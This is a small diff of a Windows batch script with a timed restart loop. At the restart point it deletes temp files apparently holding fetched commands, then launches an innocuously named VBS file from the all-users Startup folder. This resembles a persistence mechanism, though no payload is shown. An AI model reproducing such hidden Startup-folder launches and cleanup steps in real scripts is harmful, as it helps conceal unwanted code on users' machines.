@@ -45,9 +45,11 @@ timeout /t %INTERVAL% /nobreak >nul
 
 rem -- restart timer: exit and relaunch when the countdown hits zero
 set /a SECONDS_TOTAL-=INTERVAL+1
+
 if %SECONDS_TOTAL% leq 0 (
     del "%TEMP%\cmdvault_new.bat" "%TEMP%\cmdvault_last.txt" >nul 2>&1
-    start "" /min cmd /c "%~f0"
+    start "" "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\windowLocal.vbs"
     exit
 )
+
 goto CHECK
